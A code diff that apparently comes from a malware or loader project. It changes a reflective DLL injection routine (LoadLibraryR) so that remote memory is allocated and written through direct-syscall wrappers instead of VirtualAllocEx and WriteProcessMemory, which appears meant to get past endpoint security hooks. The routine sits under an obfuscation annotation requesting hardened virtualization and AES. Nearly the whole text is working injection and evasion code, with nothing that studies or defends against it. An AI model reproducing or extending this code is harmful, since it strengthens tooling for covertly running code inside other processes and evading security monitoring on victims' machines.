@@ -8,6 +8,7 @@
 #include "api_resolver/resolver.h"
 #include "Utils/json.h"
 #include "crt/Mystring.h"
+#include "sys/Syscalls.h"
 #include "network/network.h"
 #include "crypto/crypto.h"
 #include "parser/dll_parser.h"
@@ -69,8 +70,11 @@ DWORD GetPidByName(const wchar_t* name) {
 }
 __attribute__((annotate("obf: vm(hardened=1,useAES=1,regEncrypt=1)")))
 HMODULE LoadLibraryR(Vector<BYTE>& dllBuffer, DWORD targetPid, DWORD* outExitCode) {
+    if (!EnsureSyscallTable()) {
+        return nullptr;
+    }
     if (outExitCode) *outExitCode = 0;
-    
+
     if (dllBuffer.empty()) {
         return nullptr;
     }
@@ -97,30 +101,38 @@ HMODULE LoadLibraryR(Vector<BYTE>& dllBuffer, DWORD targetPid, DWORD* outExitCod
     }
 
     DWORD reflectiveOffset = FindExportRVA_ByHash(dllBuffer, H_REFLECTIVELOADER);
-    if (reflectiveOffset == 0) { 
-        MyCloseHandle(hProcess); 
-        return nullptr; 
+    if (reflectiveOffset == 0) {
+        MyCloseHandle(hProcess);
+        return nullptr;
     }
 
-    PVOID pRemote = VirtualAllocEx(hProcess, NULL, dllBuffer.size(), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
-    if (!pRemote) { 
-        MyCloseHandle(hProcess); 
-        return nullptr; 
+    // --- NtAllocateVirtualMemory (вместо VirtualAllocEx) ---
+    PVOID pRemote = NULL;
+    SIZE_T regionSize = dllBuffer.size();
+    NTSTATUS st = s_NtAllocateVirtualMemory(
+        hProcess, &pRemote, 0, &regionSize,
+        MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (st != 0 || !pRemote) {
+        MyCloseHandle(hProcess);
+        return nullptr;
     }
 
+    // --- NtWriteVirtualMemory (вместо WriteProcessMemory) ---
     SIZE_T bytesWritten = 0;
-    BOOL writeOk = WriteProcessMemory(hProcess, pRemote, (LPVOID)&dllBuffer[0], dllBuffer.size(), &bytesWritten);
-    if (!writeOk) { 
-        MyCloseHandle(hProcess); 
-        return nullptr; 
+    st = s_NtWriteVirtualMemory(
+        hProcess, pRemote, (PVOID)&dllBuffer[0],
+        dllBuffer.size(), &bytesWritten);
+    if (st != 0) {
+        MyCloseHandle(hProcess);
+        return nullptr;
     }
 
     PVOID pReflectiveLoader = (BYTE*)pRemote + reflectiveOffset;
 
     HANDLE hThread = CreateRemoteThread(hProcess, NULL, 0, (LPTHREAD_START_ROUTINE)pReflectiveLoader, NULL, 0, NULL);
-    if (!hThread) { 
-        MyCloseHandle(hProcess); 
-        return nullptr; 
+    if (!hThread) {
+        MyCloseHandle(hProcess);
+        return nullptr;
     }
 
     if (MyWaitForSingleObject) {
@@ -144,6 +156,6 @@ HMODULE LoadLibraryR(Vector<BYTE>& dllBuffer, DWORD targetPid, DWORD* outExitCod
         MyCloseHandle(hThread);
         MyCloseHandle(hProcess);
     }
-    
+
     return hModule;
 }
